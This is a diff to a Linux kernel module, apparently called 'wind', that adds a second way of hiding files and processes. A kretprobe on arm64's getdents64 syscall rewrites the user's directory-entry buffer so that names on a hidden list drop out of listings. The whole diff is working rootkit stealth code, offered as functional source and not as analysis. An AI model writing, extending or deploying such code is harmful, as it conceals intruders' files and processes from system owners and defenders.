@@ -30,6 +30,7 @@
 #include <linux/limits.h>
 #include <asm/ptrace.h>
 #include "process.h"
+#include "sym.h"
 
 #define MAX_HIDDEN_FILES 16
 #define MAX_HIDDEN_PIDS  64
@@ -49,6 +50,19 @@ static const char dot_name[] = ".";
 static bool hide_enable = true;
 module_param_named(hide_enable, hide_enable, bool, 0644);
 MODULE_PARM_DESC(hide_enable, "1=启用文件/进程隐藏(默认), 0=只登记不挂探针");
+
+/*
+ * hide_mode: 隐藏的实现方式
+ *   0 = 关闭
+ *   1 = filldir 探针(默认; 不改目录枚举逻辑, 最安全, 但部分内核对
+ *       static 的 filldir64 探针挂得上却不命中)
+ *   2 = getdents64 返回后重写用户缓冲(只动调用者的 dirent 缓冲区,
+ *       完全不碰内核 dir_context; 需要手动打开:
+ *       insmod wind.ko hide_mode=2)
+ */
+static int hide_mode = 1;
+module_param_named(hide_mode, hide_mode, int, 0644);
+MODULE_PARM_DESC(hide_mode, "0=off 1=filldir 探针(默认) 2=getdents64 缓冲重写");
 #define HIDE_MAX_PROBES 3
 static struct kprobe kp_filldir[HIDE_MAX_PROBES];
 static int kp_filldir_n;
@@ -69,6 +83,10 @@ static int ensure_registered(void)
 
 	if (!READ_ONCE(hide_enable))
 		return 0;	/* 关了就当成功, 不影响调用方 */
+	if (READ_ONCE(hide_mode) == 2)
+		return hide_gd_install();
+	if (READ_ONCE(hide_mode) <= 0)
+		return 0;
 	if (kp_filldir_n)
 		return 0;
 
@@ -173,6 +191,108 @@ static int filldir64_pre_handler(struct kprobe *p, struct pt_regs *regs)
 	return 0;
 }
 
+/* ---------------- hide_mode=2: getdents64 返回缓冲重写 ----------------
+ * kretprobe __arm64_sys_getdents64(fd, dirent, count):
+ * 系统调用返回后, 在用户缓冲里把命中隐藏名单的 linux_dirent64 项删掉,
+ * 后面的项前移, 并修正返回值。全程只碰调用者的用户内存, 不改内核的
+ * dir_context/actor, 不可能影响别的进程的目录枚举。
+ */
+struct hide_gd_args {
+	void __user *buf;
+	unsigned int count;
+};
+
+static struct kretprobe hide_gd_krp = {
+	.kp.symbol_name = "__arm64_sys_getdents64",
+	.data_size = sizeof(struct hide_gd_args),
+	.maxactive = 32,
+};
+
+static int hide_gd_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+	struct hide_gd_args *a = (void *)ri->data;
+
+	a->buf = (void __user *)regs->regs[1];
+	a->count = (unsigned int)regs->regs[2];
+	return 0;
+}
+
+static int hide_gd_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+	struct hide_gd_args *a = (void *)ri->data;
+	long n = (long)regs_return_value(regs);
+	unsigned long rpos = 0, wpos = 0;
+	u8 hdr[19];
+	char name[NAME_MAX + 1];
+
+	if (n <= 0 || !a->buf)
+		return 0;
+	if (!READ_ONCE(hidden_file_count) && !READ_ONCE(hidden_pid_count))
+		return 0;
+
+	while (rpos + sizeof(hdr) <= (unsigned long)n) {
+		u16 reclen;
+		int namlen;
+
+		if (wind_copy_from_user_nofault(hdr,
+				(const u8 __user *)a->buf + rpos, sizeof(hdr)))
+			break;
+		reclen = *(u16 *)(hdr + 16);
+		/* d_reclen 必须 >= 20、8 字节对齐、且不越过本次返回长度 */
+		if (reclen < 20 || (reclen & 7) ||
+		    rpos + reclen > (unsigned long)n)
+			break;
+		namlen = (int)reclen - 19;
+		if (namlen <= 0 || namlen > NAME_MAX)
+			break;
+		if (wind_copy_from_user_nofault(name,
+				(const u8 __user *)a->buf + rpos + 19, namlen))
+			break;
+		name[namlen - 1] = '\0';	/* 尾部 NUL 在 reclen 内 */
+		if (name_is_hidden(name, namlen - 1)) {
+			g_wind_hide_hits++;
+			rpos += reclen;
+			continue;
+		}
+		if (wpos != rpos) {
+			if (wind_copy_to_user_nofault((u8 __user *)a->buf + wpos,
+					hdr, sizeof(hdr)) ||
+			    wind_copy_to_user_nofault((u8 __user *)a->buf + wpos + 19,
+					name, namlen))
+				break;
+		}
+		wpos += reclen;
+		rpos += reclen;
+	}
+	if (wpos != rpos)
+		regs_set_return_value(regs, wpos);
+	return 0;
+}
+
+static int hide_gd_install(void)
+{
+	int ret;
+
+	if (hide_gd_krp.kp.addr)
+		return 0;
+	hide_gd_krp.entry_handler = hide_gd_entry;
+	hide_gd_krp.handler = hide_gd_ret;
+	ret = register_kretprobe(&hide_gd_krp);
+	if (ret) {
+		pr_info("[wind-hide] getdents64 kretprobe 失败 %d\n", ret);
+		memset(&hide_gd_krp.kp, 0, sizeof(hide_gd_krp.kp));
+		return ret;
+	}
+	g_wind_hide_probes = 1;
+	pr_info("[wind-hide] kretprobe 挂在 __arm64_sys_getdents64\n");
+	return 0;
+}
+
+int wind_hide_mode_get(void)
+{
+	return READ_ONCE(hide_mode);
+}
+
 int hide_file(const char *path)
 {
 	const char *base;
@@ -220,6 +340,10 @@ int hide_process(pid_t pid)
 
 int unhide_all(void)
 {
+	if (hide_gd_krp.kp.addr) {
+		unregister_kretprobe(&hide_gd_krp);
+		memset(&hide_gd_krp.kp, 0, sizeof(hide_gd_krp.kp));
+	}
 	while (kp_filldir_n > 0)
 		unregister_kprobe(&kp_filldir[--kp_filldir_n]);
 	g_wind_hide_probes = 0;
